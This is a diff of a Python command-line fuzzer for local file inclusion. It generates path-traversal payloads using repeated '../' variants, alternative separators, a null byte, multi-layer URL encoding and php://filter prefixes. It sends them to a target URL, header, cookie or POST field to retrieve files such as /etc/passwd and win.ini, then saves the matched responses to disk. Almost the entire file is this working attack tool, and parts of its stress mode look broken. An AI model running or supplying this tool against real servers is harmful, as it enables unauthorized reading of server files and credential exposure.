@@ -1,221 +1,518 @@
+#!/usr/bin/env python3
 import argparse
 import os
 import random
+import re
 import requests
 import string
 import sys
 import time
-import urllib
 
+def string_hex(txt, ignore_chars=string.ascii_letters+string.digits, prefix="%"):
+    hexstr = ""
+
+    for c in txt:
+        if c not in ignore_chars:
+            hexstr += prefix + c.encode().hex()
+        else:
+            hexstr += c
+
+    return hexstr
+
+def random_string(n):
+    return ''.join(random.choices(string.ascii_letters + string.digits, k=n))
+
+def count_lines(txt):
+    return len(txt.split('\n'))
+
+def count_words(txt):
+    return len(txt.split())
 
 def random_traversal(n):
     path = ''
-
     for x in range(n):
         dot = '.' * random.randint(1,4)
         slash = '/' * random.randint(1,3)
         path += dot + slash
         if dot == '.': path += '../'
-
     return path + "/"
 
-
 def generate_traversal(method, nb):
-
     list_prefix = ['../', '..//', '....//']
-    path = ''
-
+    
     if method > len(list_prefix):
+        path = ''
         for x in range(nb):
             path += random.choice(list_prefix)
+        return path
     else:
-        path = list_prefix[method] * nb
-
-    return path
-
+        return list_prefix[method] * nb
 
 def replace_traversal(payload, method):
     list_prefix = ['/', '\\', '\\\\', '/./']
-    return payload.replace('/', list_prefix[method])
-    
+    return payload.replace('/', list_prefix[method])    
 
-def build_payload(filename, nb_parent = 10, urlencode = 0, path_prefix = "",
-                append_null = False, traversal_method = 0, var = '',
-                dir_separator = 0):
+def build_payload(filename, args):
 
-    #evade_remove_backpath = False
-    null = "\x00"
+    if args.var:
+        filename = filename.replace('[VAR]', args.var)
 
-    filename = filename.replace('[VAR]', var)
-
-    if traversal_method == 999:
-        back_to_root = random_traversal(nb_parent) 
+    if args.variant == 999:
+        back_to_root = random_traversal(args.depth) 
     else:
-        back_to_root = generate_traversal(traversal_method, nb_parent)
+        back_to_root = generate_traversal(args.variant, args.depth)
 
-    back_to_root = replace_traversal(back_to_root, dir_separator)
+    back_to_root = replace_traversal(back_to_root, args.separator)
     payload = back_to_root + filename
 
-    if path_prefix:
-        payload = path_prefix + payload
+    if args.prefix:
+        payload = args.prefix + payload
 
-    if append_null:
-        payload = payload + urllib.parse.quote(null)
+    if args.encode == 1:
+        payload = string_hex(payload, string.ascii_letters+string.digits+".")
+    elif args.encode == 2:
+        payload = string_hex(payload, string.ascii_letters+string.digits+".")
+        payload = string_hex(payload, string.ascii_letters+string.digits+".")
+    elif args.encode == 3:
+        payload = string_hex(payload, string.ascii_letters+string.digits)
+    elif args.encode == 4:
+        payload = string_hex(payload, ignore_chars="")
+    elif args.encode == 5:
+        payload = string_hex(payload, ignore_chars="")
+        payload = string_hex(payload, ignore_chars=string.ascii_letters+string.digits)
 
-    for x in range(urlencode):
-        payload = urllib.parse.quote(payload, safe='')
+    if args.null:
+        payload = payload + "%00"
 
     return payload
 
+def do_query(args, payload):
 
-def check_url(base_url, payload):
-    return requests.get(base_url + payload)
+    url, method, timeout, proxy = args.url, args.method, args.timeout, args.proxy
 
+    if "LFI" in url:
+        url = url.replace("LFI", payload)
 
-def check_result(result, success_code = None, error_code = None, min_length = None, success_string = None, error_string = None):
-    check = True
+    headers = parse_replace(args.headers, payload)
+    cookies = parse_replace(args.cookies, payload)
+    data = parse_replace(args.data, payload)
 
-    if success_code is not None and result.status_code not in success_code:
-        check = False
+    start_time = time.time()
 
-    if error_code is not None and result.status_code in error_code:
-        check = False
-
-    if min_length is not None and len(result.text) <= min_length:
-        check = False
-
-    if success_string is not None and success_string not in result.text:
-        check = False
-
-    if error_string is not None and error_string in result.text:
-        check = False
-
-    return check
-
-
-def download(result, payload, output_dir):
-
-    payload = urllib.parse.unquote(payload)
-    filename = payload.replace('/', '_')
-
-    with open(output_dir + "/" + filename, 'w') as f:
-        f.write(result.text)
-
-
-def stress(args):
-    #with open(args.wordlist, 'r') as f:
-    """
-    for filename in f:
-        if filename[0] == "#":
-            continue
-        filename = filename.strip()
-    """
-    for filename in ['/etc/passwd','C:/Windows/win.ini']:
-        for parent in range(9,10):
-            for encode in range(3):
-                for sep in range(4):
-                    for method in [0,1,2,999]:
-                        for prefix in ['', args.path_prefix, 'my_fake_folder/', '/var/www/html/']:
-
-                            payload = build_payload(filename, nb_parent=parent, urlencode=encode, path_prefix=prefix, append_null=False, traversal_method=method, dir_separator=sep)
-                            result = check_url(args.url, payload)
-                            if check_result(result, args.success_code, args.error_code, args.min_length, args.success_string, args.error_string):
-                                print(f'status {result.status_code}, length {len(result.text)}, payload {payload}')
-
-                            payload = build_payload(filename, nb_parent=parent, urlencode=encode, path_prefix=prefix, append_null=True, traversal_method=method, dir_separator=sep)
-                            result = check_url(args.url, payload)
-                            if check_result(result, args.success_code, args.error_code, args.min_length, args.success_string, args.error_string):
-                                print(f'status {result.status_code}, length {len(result.text)}, payload {payload}')
+    if method == "GET":
+        response = requests.get(url, headers=headers, cookies=cookies, timeout=timeout, proxies=proxy)
     
+    elif method == "POST":
+        if "Content-Type" not in headers:
+            headers["Content-Type"] = "application/x-www-form-urlencoded"
+
+        response = requests.post(url, data=data, headers=headers, cookies=cookies, timeout=timeout, proxies=proxy)
+
+    duration = round((time.time() - start_time) * 1000, 3)
+
+    status_code = response.status_code
+    lines = count_lines(response.text)
+    words = count_words(response.text)
+    size = len(response.text)
+    text = response.text
+
+    return status_code, lines, words, size, text, duration
+
+def parse_range_arg(txt):
+    if not txt:
+        return []
+
+    result = []
+    for token in map(str.strip, txt.split(",")):
+        if re.fullmatch(r"\d+", token):
+            result.append(int(token))
+
+        elif re.fullmatch(r"\d+\s*-\s*\d+", token):
+            start, end = map(int, re.split(r"\s*-\s*", token))
+            if start > end:
+                continue
+            result.extend(list(range(start, end+1)))
+
+    return result
+
+
+def parse_multiple_args(arg):
+    data = {}
+    for a in arg or []:
+        if "=" in a:
+            key, value = a.split('=', 1)
+            data[key] = value
+        else:
+            data[a] = ""
+
+    return data
+
+
+def compare_duration(x, condition):
+    if len(condition) < 2:
+        return None
+
+    if condition[0] not in ["<", ">"]:
+        return None
+
+    try:
+        y = int(condition[1:])
+    except Exception as e:
+        return None
+
+    if condition[0] == "<":
+        return x < y
+    else:
+        return x > y
+
+
+def parse_replace(data, payload):
+    if data:
+        for key in data:
+            if "LFI" in data[key]:
+                data[key] = data[key].replace("LFI", payload)
+
+        return data
+    return {}
+
+
+
+def result_filtered(args, status_code, lines, words, size, text, duration):
+    
+    checks = []
+
+    if args.fc:
+        checks.append(status_code in args.fc)
+
+    if args.fl:
+        checks.append(lines in args.fl)
+
+    if args.fw:
+        checks.append(words in args.fw)
+
+    if args.fr:
+        checks.append(args.fr in text)
+
+    if args.fs:
+        checks.append(size in args.fs)
+
+    if args.ft:
+        ret = compare_duration(duration, args.ft)
+        if ret is not None:
+            checks.append(ret)
+
+    if len(checks) == 0:
+        return False
+
+    if args.fmode == "or":
+        return True in checks
+    else:
+        return False not in checks
+
+def result_match(args, status_code, lines, words, size, text, duration):
+    
+    checks = []
+
+    if args.mc:
+        checks.append(status_code in args.mc)
+
+    if args.ml:
+        checks.append(lines == args.ml)
+
+    if args.mw:
+        checks.append(words == args.mw)
+
+    if args.mr:
+        checks.append(args.mr in text)
+
+    if args.ms:
+        checks.append(size == args.ms)
+
+    if args.mt:
+        ret = compare_duration(duration, args.mt)
+        if ret is not None:
+            checks.append(ret)
+
+    if len(checks) == 0:
+        return False
+
+    if args.mmode == "or":
+        return True in checks
+    else:
+        return False not in checks
+
+def write_file(directory, filename, txt):
+
+    filename = filename.replace('/', '_')
+    with open(directory + "/" + filename, 'w') as f:
+        f.write(txt)
+
+
+def stress(args, filename):
+
+    parameters = {}
+
+    for depth in [0,5,10]:
+        for encode in [0,1,2]:
+            for sep in [0,1,2,3]:
+                for variant in [0,1,2,999]:
+                    for prefix in ['', random_string(8), '/var/www/html/']:
+                        for append_null in [True, False]:
+
+                            payload = build_payload(filename, args)
+                            
+                            status_code, lines, words, size, text, duration = do_query(args, payload)
+
+                            if not result_filtered(args, status_code, lines, words, size, text, duration) and \
+                                    result_match(args, status_code, lines, words, size, text, duration):
+                                
+                                if not parameters:
+                                    parameters = {"depth": depth, "encode": encode, "sep": sep, "variant": variant, "prefix": prefix, "null": append_null}
+                                print(f'{filename}\t\t[Status: {status_code}, Size: {size}, Words: {words}, Lines: {lines}, Duration: {duration}ms')
+    if parameters:
+        print("Found working parameters: ")
+        print(parameters)
+
+
 
 
 def msg_usage(name=None):
     return f'''
     {name} -u http://site.com/?page= -w lfi_list.txt
-Traverse 5 dirs, encode once, look for typical /etc/password content
-    {name} -u http://site.com/?page= -w lfi_list.txt -t 5 -e 1 -ss "root:x:0:0"
-Use PHP filter, download findings
-    {name} -u http://site.com/?page= -w lfi_list.txt -p 'php://filter/convert.base64-encode/resource=' -d 'dump/'
- 
 '''
+
+def print_args(args):
+    
+    print("_" * 50)
+    print(f"""
+ :: Method           : {args.method}
+ :: URL              : {args.url}
+ :: Wordlist         : LFI: {args.wordlist}
+ :: Timeout          : {args.timeout}
+""", end="")
+
+    if args.headers:
+        print(f" :: Headers          : {args.headers}")
+    if args.cookies:
+        print(f" :: Cookies          : {args.cookies}")
+    if args.data:
+        print(f" :: Data             : {args.data}")
+    if args.var:
+        print(f" :: Var              : {args.var}")
+    if args.proxy:
+        print(f" :: Proxy            : {args.proxy}")
+
+    if args.mc:
+        print(f" :: Matcher          : Response status: {args.mc}")
+    if args.ml:
+        print(f" :: Matcher          : Response lines: {args.ml}")
+    if args.mr:
+        print(f" :: Matcher          : Response regex: {args.mr}")
+    if args.ms:
+        print(f" :: Matcher          : Response size: {args.ms}")
+    if args.mt:
+        print(f" :: Matcher          : Response time: {args.mt}")
+    if args.mw:
+        print(f" :: Matcher          : Response words: {args.mw}")
+
+    if args.fc:
+        print(f" :: Filter           : Response status: {args.fc}")
+    if args.fl:
+        print(f" :: Filter           : Response lines: {args.fl}")
+    if args.fr:
+        print(f" :: Filter           : Response regex: {args.fr}")
+    if args.fs:
+        print(f" :: Filter           : Response size: {args.fs}")
+    if args.ft:
+        print(f" :: Filter           : Response time: {args.ft}")
+    if args.fw:
+        print(f" :: Filter           : Response words: {args.fw}")
+
+    print("_" * 50)
+    print()
+
+
+def is_keyword_set(args, keyword="LFI"):
+
+    if keyword in args.url:
+        return True
+
+    if args.headers and True in [True for header in args.headers if keyword in header]:
+        return True
+
+    if args.cookies and True in [True for cookie in args.cookies if keyword in cookie]:
+        return True
+
+    if args.data and True in [True for d in args.data if keyword in d]:
+        return True
+
+    return False
+
+
+def print_query(args, payload):
+
+    url, method, proxy = args.url, args.method, args.proxy
+
+    if "LFI" in url:
+        url = url.replace("LFI", payload)
+
+    headers = parse_replace(args.headers, payload)
+    cookies = parse_replace(args.cookies, payload)
+    data = parse_replace(args.data, payload)
+
+    session = requests.Session()
+
+    request = requests.Request(
+        method,
+        url,
+        headers=headers,
+        cookies=cookies,
+        data=data,
+        )
+
+    prepared = session.prepare_request(request)
+
+    print(prepared.method, prepared.url)
+    
+    for key in prepared.headers:
+        print(f"{key}: {prepared.headers[key]}")
+    print(f"POST body: {prepared.body}")
+    print()
 
 def main():
 
-    parser = argparse.ArgumentParser(description='LFI Fuzzer', usage=msg_usage('%(prog)s'))
-    group1 = parser.add_argument_group('Required parameters')
-    group1.add_argument('-u', '--url', metavar='', required=True, help='URL to fuzz')
-    group1.add_argument('-w', '--wordlist', metavar='', required=True)
-    group2 = parser.add_argument_group('Fuzz parameters')
-    group2.add_argument('-t', '--nb-parent', metavar='', type=int, default=10, help='Number of times going up in directory tree')
-    group2.add_argument('-e', '--encode', metavar='', type=int, default=0, choices=[0,1,2], help='0 : no encoding, 1 : normal encoding, 2 : double encoding')
-    group2.add_argument('-p', '--path-prefix', metavar='', default='', help='Real of a fake path to prefix to payload')
-    group2.add_argument('-n', '--append-null', action='store_true', help='Add a null char at the URL end')
-    group2.add_argument('-m', '--traversal-method', metavar='', type=int, default=0, choices=[0,1,2,999], help='Traversal method : 0=../ 1=..// 2=....// 999=random')
-    group2.add_argument('-ds', '--dir-separator', metavar='', type=int, default=0, help='Dir separator : 0=/ 1=\\ 2=\\\\ 3=/./')
-    group2.add_argument('-x', '--var', metavar='', default='', help='Replace [VAR] placeholder with this value')
-    group3 = parser.add_argument_group('Fuzzing actions')
-    group3.add_argument('-s', '--stress', action='store_true', help='Try every parameters with every item of wordlist')
-    group3.add_argument('-o', '--output', action='store_true', help='Output URLs to STDOUT instead of fetching them')
-    group3.add_argument('-d', '--download', metavar='', help='Download found files in specified directory')
-    group4 = parser.add_argument_group('Filter & success/error detection')
-    group4.add_argument('-sc', '--success-code', metavar='', default=[200], type=int, action='append', help='Status code allowed')
-    group4.add_argument('-ec', '--error-code', metavar='', default=[400,403,404,500], type=int, action='append', help='Status code to ignore')
-    group4.add_argument('-l', '--min-length', metavar='', default='0', type=int, help='Minimum response length')
-    group4.add_argument('-ss', '--success-string', metavar='', help='Success string to look for')
-    group4.add_argument('-es', '--error-string', metavar='', help='Error/failure string to ignore')
+    parser = argparse.ArgumentParser(description='LFI Fuzzer') #, usage=msg_usage('%(prog)s'))
 
-    args = parser.parse_args()
+    group0 = parser.add_argument_group('Required parameters')
+    group0.add_argument('-u', '--url', required=True, help='URL to fuzz')
+    group0.add_argument('-w', '--wordlist', required=True)
+
+    group1 = parser.add_argument_group('HTTP options')
+    group1.add_argument('-H', '--headers', metavar="KEY=VALUE", type=str, action="append", help='NAME=VALUE. Multiple -H flags are accepted.')
+    group1.add_argument('-X', '--method', type=str, default="GET", choices=["GET","POST"], help='HTTP method to use')
+    group1.add_argument('-b', '--cookies', metavar="KEY=VALUE", type=str, action="append", help='NAME=VALUE. Multiple -b flags are accepted.')
+    group1.add_argument('-d', '--data', metavar="KEY=VALUE", type=str, action="append", help='POST data')
+    group1.add_argument('-t', '--timeout', type=int, default=10, help='HTTP request timeout in seconds. (default: 10)')
+    group1.add_argument('-x', '--proxy', type=str, help='Proxy URL (SOCKS5 or HTTP). For example: http://127.0.0.1:8080 or socks5://127.0.0.1:8080')
+
+    group2 = parser.add_argument_group('Fuzz parameters')
+    group2.add_argument('-D', '--depth', type=int, default=10, help='Number of times going up in directory tree')
+    group2.add_argument('-e', '--encode', type=int, default=0, choices=[0,1,2,3,4,5], help='0 : no encoding, 1 : normal encoding, 2 : double encoding')
+    group2.add_argument('-p', '--prefix', default='', help='Real of a fake path to prefix to payload')
+    group2.add_argument('-n', '--null', action='store_true', help='Add a null char at the URL end')
+    group2.add_argument('-v', '--variant', type=int, default=0, choices=[0,1,2,999], help='Traversal method : 0=../ 1=..// 2=....// 999=random')
+    group2.add_argument('-s', '--separator', type=int, default=0, choices=[0,1,2,3], help='Dir separator : 0=/ 1=\\ 2=\\\\ 3=/./')
+    group2.add_argument('--var', default='', help='Replace [VAR] placeholder with this value')
+
+    group3 = parser.add_argument_group('Behaviours')
+    group3.add_argument('-S', '--stress', action='store_true', help='Try every parameters with every item of wordlist')
+    group3.add_argument('-o', '--print', action='store_true', help="Don't fuzz, only output URLs to STDOUT")
+    group3.add_argument('-od', help='Directory path to store matched results to')
+    group3.add_argument('--debug', action='store_true', help='Debug')
+
+    group4 = parser.add_argument_group('Matcher options')
+    group4.add_argument('-mc', type=str, help='Match HTTP status codes, or "all" for everything. (default: 200-299,301,302,307,401,403,405,500)')
+    group4.add_argument('-ml', type=int, help='Match amount of lines in response')
+    group4.add_argument('-mmode', default="or", type=str, choices=['or','and'], help='Matcher set operator. Either of: and, or (default: or)')
+    group4.add_argument('-mr', type=str, help='Match regexp')
+    group4.add_argument('-ms', type=int, help='Match HTTP response size')
+    group4.add_argument('-mt', type=str, help='Match how many milliseconds to the first response byte, either greater or less than. EG: >100 or <100')
+    group4.add_argument('-mw', type=int, help='Match amount of words in response')
+
+    group5 = parser.add_argument_group('Filter options')
+    group5.add_argument('-fc', type=str, help='Filter HTTP status codes from response. Comma separated list of codes and ranges')
+    group5.add_argument('-ft', type=str, help='Filter by amount of lines in response. Comma separated list of line counts and ranges')
+    group5.add_argument('-fl', type=str, help='Filter by amount of lines in response. Comma separated list of line counts and ranges')
+    group5.add_argument('-fs', type=str, help='Filter HTTP response size. Comma separated list of sizes and ranges')
+    group5.add_argument('-fr', type=str, help='Filter regexp')
+    group5.add_argument('-fmode', default="or", type=str, choices=['or','and'], help='Filter set operator. Either of: and, or (default: or)')
+    group5.add_argument('-fw', type=str, help='Filter by amount of words in response. Comma separated list of word counts and ranges')
+    
+    args, letftovers = parser.parse_known_args()
 
     if args.wordlist and not os.path.isfile(args.wordlist):
         print(f"[-] {args.wordlist} not found")
         exit()
 
-    if args.download and not os.path.isdir(args.download):
-        print(f"[-] {args.download} not found")
+    if args.od and not os.path.isdir(args.od):
+        print(f"[-] {args.od} not found")
         exit()
+
+    if not is_keyword_set(args):
+        print(f"[-] Keyword LFI not found in URL, headers, cookies or POST data")
+        exit()
+
+    if not args.mc and not args.ml and not args.mr and not args.ms and not args.mt and not args.mw:
+        args.mc = "200-299,301,302,307,401,403,405,500"
+
+    print_args(args)
+
+    args.mc = parse_range_arg(args.mc)
+    args.fc = parse_range_arg(args.fc)
+    args.fl = parse_range_arg(args.fl)
+    args.fs = parse_range_arg(args.fs)
+    args.fw = parse_range_arg(args.fw)
+
+    args.headers = parse_multiple_args(args.headers)
+    args.cookies = parse_multiple_args(args.cookies)
+    args.data = parse_multiple_args(args.data)
+
+    if args.data and args.method not in ["POST"]:
+        print(f"[-] Can't send POST data with method {args.method}")
+        exit()
+
+    if args.prefix and args.prefix[-1] != "/":
+        print(f"[?] Warning: prefix doesn't end with /, it may not fit as a directory")
+        exit()
+
+    if args.proxy:
+        idx = args.proxy.find(':')
+        if idx:
+            scheme = args.proxy[0:idx]
+            args.proxy = {scheme: args.proxy}
+        else:
+            args.proxy = {'http': args.proxy}
+
 
     if args.stress:
-        stress(args)
+        stress(args, "/etc/passwd")
         exit()
-
-
-    #Testing URL with a random payload
-    payload = ''.join(random.choices(string.ascii_letters + string.digits, k=20))
-    print(f'Testing URL with random payload : {payload}')
-
-    result = check_url(args.url, payload.strip())
-    print(f'{payload} : status {result.status_code}, length {len(result.text)})')
-    time.sleep(0.5)
-
 
     with open(args.wordlist, 'r') as f:
 
-        for filename in f:
-            if filename[0] == "#":
+        for original_line in f:
+
+            line = processed_line = original_line = original_line.strip()
+
+            if not line or line[0] == "#":
                 continue
 
-            filename = filename.strip()
+            if "[VAR]" in line and not args.var:
+                continue
 
-            payload = build_payload(filename, nb_parent=args.nb_parent, urlencode=args.encode, path_prefix=args.path_prefix, 
-                                        append_null=args.append_null, traversal_method=args.traversal_method, var=args.var,
-                                        dir_separator=args.dir_separator)
+            if args.depth > 0 and line[0] == "/":
+                line = line[1:]
 
-            print("\r", payload, end='')
+            processed_line = original_line.replace("[VAR]", args.var)
 
-            if args.output:
-                print(args.url, payload, sep='')
 
-            else:
-                result = check_url(args.url, payload)
+            payload = build_payload(line, args)
 
-                #Only print results successfully passing test(s). No test = output every result
-                if check_result(result, args.success_code, args.error_code, args.min_length, args.success_string, args.error_string):
+            status_code, lines, words, size, text, duration = do_query(args, payload)
 
-                    print(f'{filename} : status {result.status_code}, length {len(result.text)}, payload {payload}')
-                    
-                    if args.download:
-                        download(result, filename.replace('[VAR]', args.var), args.download)
+
+            if not result_filtered(args, status_code, lines, words, size, text, duration) and \
+                    result_match(args, status_code, lines, words, size, text, duration):
+
+                if args.debug:
+                    print_query(args, payload)
+
+                print(f'{processed_line[-60:]:<60} [Status: {status_code}, Size: {size}, Words: {words}, Lines: {lines}, Duration: {duration}ms]')
+                
+                if args.od:
+                    write_file(args.od, processed_line, text)
 
 
 if __name__ == "__main__":
     main()
+    print(f" :: Done")
